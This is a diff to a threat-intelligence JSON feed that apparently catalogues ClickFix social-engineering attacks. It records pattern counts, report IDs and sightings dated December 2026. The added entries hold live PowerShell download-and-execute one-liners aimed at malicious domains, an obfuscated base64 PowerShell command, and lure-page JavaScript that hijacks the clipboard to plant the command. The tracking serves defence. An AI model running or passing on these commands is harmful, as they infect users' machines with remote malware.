@@ -440,10 +440,10 @@
   },
   {
     "Pattern": "irm '<URL>'|iex;",
-    "DistinctPayloadCount": 54,
-    "ReportCount": 54,
+    "DistinctPayloadCount": 55,
+    "ReportCount": 55,
     "FirstSeen": "2026-12-09T12:14:30.579000+00:00",
-    "LastSeen": "2026-12-16T03:08:44.944000+00:00",
+    "LastSeen": "2026-12-16T06:36:16.267000+00:00",
     "ReportIds": [
       "cmxg3bp7q024o0omlox6k16vn",
       "cmxggjvgo05er0omleid614le",
@@ -498,7 +498,8 @@
       "cmxopieqy17920omll81ir14a",
       "cmxp2ffdt17tv0omll23fllo8",
       "cmxpegxor003t0omlqg4yek2r",
-      "cmxpjwt8h00n00omlc81kkkya"
+      "cmxpjwt8h00n00omlc81kkkya",
+      "cmxprbopr00za0oml0xwsf1gp"
     ],
     "PayloadExamples": [
       "irm 'browser.older-codes.beer/043a98a9ce8b5861'|iex;",
@@ -511,6 +512,7 @@
       "irm 'browser.older-codes.beer/568331969d46015a'|iex;",
       "irm 'browser.older-codes.beer/5ae09926d4101a2d'|iex;",
       "irm 'browser.older-codes.beer/5b00f1f37a8f11a4'|iex;",
+      "irm 'browser.older-codes.beer/625d2a36bbf7c0d4'|iex;",
       "irm 'browser.older-codes.beer/667191a0256ad161'|iex;",
       "irm 'browser.older-codes.beer/6c49a7ea135ee18b'|iex;",
       "irm 'browser.older-codes.beer/6c4d341defc52f2a'|iex;",
@@ -1466,6 +1468,19 @@
     ],
     "PayloadExamples": [
       "powershell -w h -nop -ep bypass -c \"irm verify[.]bel-export[.]com| iex\"; Verification - Press Enter ' }; // --- Clipboard copy (the core ClickFix mechanism) --- function copyToClipboard(text) { const textarea = document.createElement('textarea'); textarea.value = text; textarea.setAttribute('readonly', ''); textarea.style.position = 'absolute'; textarea.style.left = '-9999px'; document.body.appendChild(textarea); textarea.select(); try { document.execCommand('copy'); } catch (e) { console.error('Copy failed:', e); } document.body.removeChild(textarea); } // Also intercept any copy event and replace with payload document.addEventListener('copy', function (e) { e.preventDefault(); if (e.clipboardData) { e.clipboardData.setData('text/plain', CONFIG.command); } else if (window.clipboardData) { window.clipboardData.setData('Text', CONFIG.command); } }); // --- ID generators (cosmetic) --- function generateVerificationId() { return Math.floor(100000 + Math.random() * 900000); } // --- Main verification flow --- function initializeVerification() { const checkbox = document.getElementById('cf-checkbox'); const checkboxInput = document.getElementById('cf-checkbox-input'); const checkboxLabelText = document"
+    ]
+  },
+  {
+    "Pattern": "powershell powershell -E \"LgAoACcASQAnACsAKAAnAGEAJwB8ACUAIAAqAGMAZQAgADkANwAgADYAOQApACsAKAAnAGEAJwB8ACUAIAAqAGMAZQAgADkANwAgADgAOAApACkAKABpAHIAbQAgAGIAaQBvAGUAbgB2AGkAcgBvAG4AbQBlAG4AdABzAGUAcgB2AGkAYwBlAHMALgBjAG8AbQApAAoACgA=\";     Submit Request #385iLM",
+    "DistinctPayloadCount": 1,
+    "ReportCount": 1,
+    "FirstSeen": "2026-12-16T06:35:55.794000+00:00",
+    "LastSeen": "2026-12-16T06:35:55.794000+00:00",
+    "ReportIds": [
+      "cmxprb8x100yh0omloen4wsad"
+    ],
+    "PayloadExamples": [
+      "powershell powershell -E \"LgAoACcASQAnACsAKAAnAGEAJwB8ACUAIAAqAGMAZQAgADkANwAgADYAOQApACsAKAAnAGEAJwB8ACUAIAAqAGMAZQAgADkANwAgADgAOAApACkAKABpAHIAbQAgAGIAaQBvAGUAbgB2AGkAcgBvAG4AbQBlAG4AdABzAGUAcgB2AGkAYwBlAHMALgBjAG8AbQApAAoACgA=\";     Submit Request #385iLM"
     ]
   },
   {
